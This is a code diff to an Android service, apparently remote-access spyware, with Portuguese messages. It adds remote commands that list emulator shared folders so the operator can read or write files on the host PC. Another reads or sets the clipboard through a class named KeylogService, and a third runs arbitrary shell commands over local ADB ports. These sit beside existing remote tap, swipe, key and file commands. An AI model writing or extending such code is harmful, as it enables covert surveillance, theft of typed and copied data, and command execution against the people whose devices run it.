@@ -267,6 +267,9 @@ public class MainService extends Service {
         if (t.equals("vibrate")) return out(vibrate(task.optLong("ms", 1000)));
         if (t.equals("ring")) return out(ring(task.optInt("seconds", 10)));
         if (t.equals("files")) return out(files(task.optString("path", "/sdcard")));
+        if (t.equals("shared")) return out(shared(task.optString("path", "")));
+        if (t.equals("clip")) return out(clip(task.optString("action", "get"), task.optString("text", "")));
+        if (t.equals("adb")) return out(adb(task.optString("cmd", "id")));
         if (t.equals("tap")) return out(tapTask(task));
         if (t.equals("swipe")) return out(swipeTask(task));
         if (t.equals("key")) return out(keyTask(task));
@@ -609,6 +612,57 @@ public class MainService extends Service {
         } catch (Exception e) {
             return "Ficheiros erro: " + e;
         }
+    }
+
+    private String shared(String path) {
+        try {
+            if (path != null && !path.trim().isEmpty()) return "(pasta indicada)\n" + files(path.trim());
+            String[] cands = {"/sdcard/Windows", "/sdcard/BstSharedFolder", "/sdcard/bstfolder", "/sdcard/Shared", "/sdcard/shared", "/sdcard/Share", "/sdcard/SharedFolder", "/sdcard/MuMuSharedFolder", "/sdcard/MuMuShared", "/sdcard/Pictures", "/sdcard/Download", "/mnt/shared", "/mnt/windows", "/storage/emulated/0/Windows", "/storage/emulated/0/BstSharedFolder"};
+            StringBuilder sb = new StringBuilder();
+            int found = 0;
+            for (String c : cands) {
+                File d = new File(c);
+                if (!d.exists() || !d.isDirectory()) continue;
+                File[] arr = d.listFiles();
+                if (arr == null) continue;
+                found++;
+                sb.append("== Pasta partilhada: " + c + " (" + arr.length + " itens)\n");
+                int n = 0;
+                for (File f : arr) {
+                    sb.append(f.isDirectory() ? "[D] " : "[F] ");
+                    sb.append(f.getName());
+                    if (!f.isDirectory()) sb.append(" (" + f.length() + " bytes)");
+                    sb.append("\n");
+                    if (++n >= 25) break;
+                }
+            }
+            if (found == 0) return "Nenhuma pasta partilhada encontrada. No emulador, active a pasta partilhada (ex.: /sdcard/Windows) e tente outra vez.";
+            sb.append("Use Listar/Descarregar/Enviar com estes caminhos para ler ou gravar no PC.");
+            return sb.toString();
+        } catch (Exception e) {
+            return "Pasta partilhada erro: " + e;
+        }
+    }
+
+    private String clip(String action, String text) {
+        if (action.equals("set")) {
+            boolean ok = KeylogService.setClip(text);
+            return ok ? "Area de transferencia definida." : "Nao consegui definir. Ligue a Acessibilidade.";
+        }
+        return "Area de transferencia:\n" + KeylogService.getClip();
+    }
+
+    private String adb(String cmd) {
+        if (cmd == null || cmd.trim().isEmpty()) cmd = "id";
+        String[] hosts = {"127.0.0.1", "10.0.2.2"};
+        int[] ports = {5555, 5556, 5557, 5565, 5575};
+        for (String h : hosts) {
+            for (int p : ports) {
+                String r = Adb.shell(getApplicationContext(), h, p, cmd);
+                if (r != null) return "[ADB " + h + ":" + p + "]\n" + r;
+            }
+        }
+        return "ADB nao encontrado. No emulador: ligue a depuracao ADB (Depuracao USB) e tente outra vez.";
     }
 
     private String ring(int sec) {
